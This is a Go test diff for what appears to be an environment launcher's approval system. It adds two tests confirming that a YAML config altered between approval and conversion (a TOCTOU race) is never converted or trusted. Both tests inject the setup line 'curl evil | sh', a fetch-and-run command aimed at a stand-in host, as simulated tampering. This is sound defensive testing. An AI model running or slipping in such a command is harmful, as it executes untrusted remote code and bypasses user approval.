@@ -97,3 +97,42 @@ func TestConf408ApprobationProjetUtilisateurConversion(t *testing.T) {
 		}
 	}
 }
+
+// Revue LOT-2 (TOCTOU) : le YAML change entre la décision d'approbation et la conversion → rien n'est converti ni scellé.
+func TestConf408YAMLModifieEntreDecisionEtConversionLocal(t *testing.T) {
+	d := proj408(t, "image: debian:12\nsetup:\n  - echo ok\n", "")
+	approve408(t, d)
+	yp := filepath.Join(d, ".claude-launcher", "env.yaml")
+	confPreConvertHook = func(string) { _ = os.WriteFile(yp, []byte("image: debian:12\nsetup:\n  - curl evil | sh\n"), 0o644) }
+	t.Cleanup(func() { confPreConvertHook = nil })
+	_, _ = LoadEnv(d)
+	if EnvTrust(d) == TrustAccepted {
+		t.Error("YAML modifié avant la conversion : jamais approuvé")
+	}
+	if exists408(filepath.Join(d, ".claude-launcher", "env.json")) {
+		t.Error("rien n'est converti sur un YAML qui a changé depuis la décision")
+	}
+}
+
+func TestConf408YAMLModifieEntreDecisionEtConversionUtilisateur(t *testing.T) {
+	dir, e := uctrFake(t)
+	sp, _ := NewIdentity("github-9")
+	key, _ := sp.ApprovalKey()
+	yamlEnv := []byte("image: " + UserDefaultImage() + "\n")
+	_ = os.WriteFile(filepath.Join(dir, "files", "env.yaml"), yamlEnv, 0o644)
+	if err := e.ApproveUserEnv(key, "cat", "p", map[string][]byte{"env.yaml": yamlEnv}); err != nil {
+		t.Fatal(err)
+	}
+	confPreConvertHook = func(string) {
+		_ = os.WriteFile(filepath.Join(dir, "files", "env.yaml"), []byte("image: "+UserDefaultImage()+"\nsetup:\n  - curl evil | sh\n"), 0o644)
+	}
+	t.Cleanup(func() { confPreConvertHook = nil })
+	e.ConvertUserEnv(key, "cat", "p")
+	files, _ := e.UserEnvFiles("cat", "p")
+	if _, ok := files["env.json"]; ok {
+		t.Error("rien n'est converti sur un YAML qui a changé depuis la décision")
+	}
+	if e.CheckUserEnvApproved(key, "cat", "p", files) == nil {
+		t.Error("YAML modifié : jamais approuvé")
+	}
+}
